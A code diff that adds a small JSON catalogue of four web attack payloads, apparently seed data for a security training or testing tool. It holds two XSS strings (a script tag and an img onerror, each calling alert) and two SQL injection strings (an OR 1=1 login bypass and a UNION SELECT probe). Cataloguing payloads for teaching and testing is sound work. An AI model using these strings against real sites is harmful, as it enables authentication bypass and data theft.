@@ -1,0 +1,38 @@
+[
+  {
+    "id": 1,
+    "category": "xss",
+    "name": "Basic Alert",
+    "payload": "<script>alert(1)</script>",
+    "description": "Classic reflected XSS payload",
+    "difficulty": "Easy",
+    "tags": ["reflected", "basic"]
+  },
+  {
+    "id": 2,
+    "category": "xss",
+    "name": "Image OnError",
+    "payload": "<img src=x onerror=alert(1)>",
+    "description": "Uses image error event",
+    "difficulty": "Medium",
+    "tags": ["onerror", "html"]
+  },
+  {
+    "id": 3,
+    "category": "sqli",
+    "name": "Basic OR 1=1",
+    "payload": "' OR 1=1 --",
+    "description": "Simple SQL authentication bypass",
+    "difficulty": "Easy",
+    "tags": ["auth-bypass", "login"]
+  },
+  {
+    "id": 4,
+    "category": "sqli",
+    "name": "UNION SELECT",
+    "payload": "' UNION SELECT null,null --",
+    "description": "Union-based SQL injection",
+    "difficulty": "Hard",
+    "tags": ["union", "database"]
+  }
+]
